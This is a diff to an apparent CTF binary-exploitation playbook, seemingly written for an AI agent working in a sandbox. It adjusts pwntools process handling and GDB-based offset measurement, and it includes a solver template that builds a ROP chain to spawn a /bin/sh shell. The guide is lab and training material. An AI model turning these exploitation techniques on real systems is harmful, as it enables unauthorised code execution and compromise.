@@ -13,6 +13,8 @@ The image includes pwntools, ROPgadget, ropper, GDB, pwndbg, checksec, patchelf,
 ## Recon: let checksec pick the strategy
 ```
 file ./chall
+ls -l ./chall                              # ZIP extraction may drop the executable bit
+# If this is the supplied ELF and -x is missing: chmod u+x ./chall
 checksec --file=./chall                     # or: pwn checksec ./chall
 strings -n 6 ./chall | grep -iE 'flag|/bin/sh|system|cat|token|%[dspx]'
 # If seccomp is present and ptrace works: seccomp-tools dump ./chall
@@ -72,10 +74,18 @@ For each input read, note the requested length, actual return count, subsequent 
 1. **Offset control** — own RIP or a target pointer. Derive with a cyclic pattern, never guess:
 ```python
 from pwn import *
+from subprocess import PIPE, STDOUT
 context.binary = elf = ELF('./chall')
-p = process('./chall'); p.sendline(cyclic(400, n=8)); p.wait()
-off = cyclic_find(p.corefile.read(p.corefile.rsp, 8), n=8)   # match the generator's n=8; verify the crash and offset
+p = process('./chall', stdin=PIPE, stdout=PIPE, stderr=STDOUT)
+p.sendline(cyclic(400, n=8)); p.wait()  # adapt the input sequence to the real protocol
 ```
+The sandbox has no reliable PTY or core dump. To measure the offset, reproduce that input under direct GDB, inspect the overwritten 8 bytes at the crash (RIP or the saved return address near RSP), then call `cyclic_find(observed_qword, n=8)`. For a simple stdin-only target:
+```
+python3 -c 'from pwn import cyclic; open("tmp/cyclic.in", "wb").write(cyclic(400, n=8))'
+gdb -q -nx -batch -ex 'run < tmp/cyclic.in' -ex 'info registers rip rsp' -ex 'x/6gx $rsp-0x10' ./chall
+```
+Match the generator's `n=8`. A program that expects a menu needs the same menu transcript in the GDB run; the raw pattern alone may never reach the return address.
+
 2. **Leak** — defeat ASLR/PIE/canary (one good leak usually unlocks the rest).
 3. **AAR / AAW** — read-what-where / write-what-where.
 4. **Control flow** — return addr, GOT (Partial RELRO), `__free_hook`/`__malloc_hook` (glibc ≤2.33), stack pivot, or FSOP.
@@ -207,6 +217,7 @@ Heap spray — **match the vulnerable object's `kmalloc` cache size** to the spr
 ```python
 #!/usr/bin/env python3
 from pwn import *
+from subprocess import PIPE, STDOUT
 import os, sys, hashlib, itertools
 
 context.binary = elf = ELF('./chall')
@@ -232,8 +243,7 @@ def handle_pow(io):                          # adapt parse to the EXACT line the
 
 def start():
     if args.REMOTE: return handle_pow(remote(HOST, PORT))
-    if args.GDB:    return gdb.debug(elf.path, gdbscript='b *main\nc')
-    return process(elf.path)
+    return process(elf.path, stdin=PIPE, stdout=PIPE, stderr=STDOUT)
 
 io = start()
 
@@ -254,7 +264,7 @@ rop.system(next(libc.search(b'/bin/sh\x00')))
 io.sendline(flat({OFFSET: rop.chain()}))
 io.interactive()                           # cat the flag from the REMOTE socket
 ```
-`python3 solver.py` local, `... REMOTE` target when provided, `... GDB` debug. A local build may use a placeholder; verify Flag provenance from the challenge evidence (base §1/§5).
+`python3 solver.py` local, `... REMOTE` target when provided. For debugging, launch the target directly under `gdb -q -nx ./chall`; `gdb.debug()` and pwntools' default local `process()` may require an unavailable PTY. A local build may use a placeholder; verify Flag provenance from the challenge evidence (base §1/§5).
 
 ## Remote / PoW / submission
 - Each `bash` call is a **fresh process** — for any stateful service write a `pwntools`/socket script, don't chain `nc` calls. For raw binaries over `nc`: `stty raw -echo`.
